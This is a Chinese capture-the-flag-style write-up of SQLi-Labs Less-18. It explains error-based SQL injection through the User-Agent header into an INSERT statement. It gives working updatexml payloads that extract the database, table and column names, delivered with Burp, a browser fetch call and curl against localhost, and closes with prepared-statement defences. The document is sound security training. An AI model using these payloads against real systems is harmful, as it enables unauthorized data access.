@@ -1,0 +1,279 @@
+# SQLi-Labs Less-18 User-Agent 注入 通关笔记
+
+> 前 17 关的注入点都在"你填的内容"里。
+>
+> **L18 的注入点在 HTTP 请求头——`User-Agent`。**
+>
+> 这个地方你在页面上根本看不见。
+
+---
+
+## 一、这题在干什么
+
+| 项目 | 内容 |
+| --- | --- |
+| 靶场 | SQLi-Labs |
+| 关卡 | Less-18 (Header Injection - Uagent field - Error Based) |
+| 地址 | `http://localhost/sqli-labs/Less-18/` |
+| 传参 | POST 登录 + **User-Agent 请求头** |
+| 注入点 | **`User-Agent`** |
+| 方法 | 报错注入 |
+
+---
+
+## 二、后台代码
+
+```php
+$uagent = $_SERVER['HTTP_USER_AGENT'];   // ← 取请求头
+
+// 先正常查用户（这里做了转义）
+$sql = "SELECT users.username, users.password FROM users
+        WHERE users.username=$uname and users.password=$passwd ...";
+$row = mysqli_fetch_array($result);
+
+if($row){
+    // 登录成功 → 把 UA 记进数据库
+    $insert = "INSERT INTO `security`.`uagents`
+               (`uagent`, `ip_address`, `username`)
+               VALUES ('$uagent', '$IP', $uname)";
+    mysqli_query($con1, $insert);
+    print_r(mysqli_error($con1));     // ← 报错会打印
+}
+```
+
+### 2.1 关键点
+
+| 点 | 说明 |
+| --- | --- |
+| 注入点是 `$uagent` | 来自 `User-Agent` 请求头 |
+| 语句是 `INSERT` | 不是 SELECT |
+| 有报错输出 | 可以报错注入 |
+| **必须先登录成功** | 否则 INSERT 不执行 |
+
+### 2.2 为什么"必须先登录"
+
+**`if($row)` 成立才会执行 INSERT。**
+
+**所以你得先用真实的 `admin` / `admin` 登录。**
+
+---
+
+## 三、我的解题步骤
+
+### 步骤 1：准备一次正常请求
+
+**在页面上用 `admin` / `admin` 登录。**
+
+**正常浏览器的 User-Agent 长这样：**
+
+```
+Mozilla/5.0 (Windows NT 10.0; Win64; x64) ...
+```
+
+### 步骤 2：改 User-Agent 为 payload
+
+**抓包，把 `User-Agent` 改成：**
+
+```
+1' and updatexml(1,concat(0x7e,database()),1) and '1'='1
+```
+
+**实测返回：**
+
+```
+XPATH syntax error: '~security~'
+```
+
+### 步骤 3：为什么结尾要 `and '1'='1'`
+
+**看一下拼出来的 SQL：**
+
+```sql
+INSERT INTO uagents (uagent, ip_address, username)
+VALUES ('1' and updatexml(1,concat(0x7e,database()),1) and '1'='1', '127.0.0.1', ...)
+```
+
+**注意 `VALUES (' ... ', ...)` —— 值必须是一个完整的表达式。**
+
+**你插入的 payload 顶替了整个 `'$uagent'`：**
+
+```
+'1' and updatexml(...) and '1'='1'
+└┬┘ └──────┬───────┘    └──┬──┘
+真值      报错            真值
+```
+
+**两边用 `and '1'='1'` 把表达式"缝"起来，语法才完整。**
+
+### 步骤 4：爆表名
+
+```
+1' and updatexml(1,concat(0x7e,
+(select group_concat(table_name) from information_schema.tables
+where table_schema=database()),0x7e),1) and '1'='1
+```
+
+**实测：**
+
+```
+'~emails,referers,uagents,users~'
+```
+
+### 步骤 5：爆字段名
+
+```
+1' and updatexml(1,concat(0x7e,
+(select group_concat(column_name) from information_schema.columns
+where table_name='users' and table_schema=database()),0x7e),1) and '1'='1
+```
+
+**实测：**
+
+```
+'~id,username,password~'
+```
+
+---
+
+## 四、原理分析
+
+### 4.1 什么是 Header 注入
+
+**HTTP 请求里有三种"参数"：**
+
+| 位置 | 例子 | 你平时看得见吗 |
+| --- | --- | --- |
+| URL 参数 | `?id=1` | ✅ 地址栏 |
+| POST 参数 | `uname=admin` | ❌ 要抓包 |
+| **请求头** | `User-Agent: ...` | ❌ **抓包才看得到** |
+
+**服务器可能把请求头也存进数据库（记录访问日志、统计设备）。**
+
+**只要它拼进了 SQL，就能注入。**
+
+### 4.2 为什么这关很"隐蔽"
+
+**你正常用浏览器，User-Agent 是浏览器自动带的。**
+
+**没人会想到"这里也能注入"。**
+
+**但攻击者可以随便改它。**
+
+### 4.3 为什么用 `and '1'='1'` 收尾
+
+**因为注入点在 `VALUES ('$uagent', ...)` 里，是一个"值"。**
+
+**你要让整个表达式的类型和语义都合法：**
+
+```sql
+VALUES ('1' and updatexml(...) and '1'='1', '127.0.0.1', 'admin')
+```
+
+**`and` 会把它们连成一个布尔表达式，语法合法，同时触发报错。**
+
+---
+
+## 五、抓包怎么做
+
+### 方式一：Burp
+
+1. 浏览器设代理
+2. 登录 admin/admin
+3. 拦到 POST 请求
+4. **找到 `User-Agent:` 那一行，改成 payload**
+5. Forward
+
+### 方式二：浏览器 Console
+
+```js
+fetch('/sqli-labs/Less-18/',{
+  method:'POST',
+  headers:{
+    'Content-Type':'application/x-www-form-urlencoded',
+    'User-Agent':"1' and updatexml(1,concat(0x7e,database()),1) and '1'='1"
+  },
+  body:'uname=admin&passwd=admin&submit=Submit'
+}).then(r=>r.text()).then(t=>document.body.innerHTML=t)
+```
+
+**注意：`User-Agent` 在这里是普通请求头，可以自定义。**
+
+### 方式三：curl
+
+```bash
+curl -s "http://localhost/sqli-labs/Less-18/" \
+  -d "uname=admin&passwd=admin&submit=Submit" \
+  -H "User-Agent: 1' and updatexml(1,concat(0x7e,database()),1) and '1'='1"
+```
+
+---
+
+## 六、踩坑
+
+### 坑 1：没登录成功
+
+**必须先 `admin` / `admin` 登录。**
+
+**登录失败 → INSERT 不执行 → payload 无效。**
+
+### 坑 2：忘了 `and '1'='1'`
+
+**只写 `1' and updatexml(...)` 会语法错误。**
+
+**因为 `VALUES ('1' and updatexml(...)` 里的引号没闭合。**
+
+### 坑 3：改错请求头
+
+**是 `User-Agent`，不是 `Referer`（那是 L19）。**
+
+### 坑 4：以为页面上能看到
+
+**User-Agent 在页面不显示。**
+
+**只能靠报错信息确认。**
+
+---
+
+## 七、防御
+
+### 7.1 预编译
+
+```php
+$stmt = $mysqli->prepare("INSERT INTO uagents (uagent, ip_address, username) VALUES (?, ?, ?)");
+$stmt->bind_param('sss', $uagent, $ip, $username);
+$stmt->execute();
+```
+
+### 7.2 不要相信任何请求头
+
+**`User-Agent`、`Referer`、`X-Forwarded-For`、`Cookie` 全部都是用户可控的。**
+
+**它们和 URL 参数一样不可信。**
+
+### 7.3 记录日志时的正确做法
+
+**如果要记录 UA，要么参数化，要么先转义，要么只存哈希/截断。**
+
+---
+
+## 八、总结
+
+| 要点 | 内容 |
+| --- | --- |
+| 注入点 | **`User-Agent` 请求头** |
+| 语句 | `INSERT INTO uagents ...` |
+| 前提 | 先 `admin`/`admin` 登录成功 |
+| payload | `1' and updatexml(...) and '1'='1` |
+| 结果 | `~security~` |
+
+**一句话**：
+
+> **凡是被拼进 SQL 的东西，哪怕藏在请求头里，也能注入。**
+
+---
+
+## 参考
+
+- [sqli-labs GitHub](https://github.com/Audi-1/sqli-labs)
+- [OWASP: SQL Injection](https://owasp.org/www-community/attacks/SQL_Injection)
+- [MDN: User-Agent](https://developer.mozilla.org/zh-CN/docs/Web/HTTP/Headers/User-Agent)
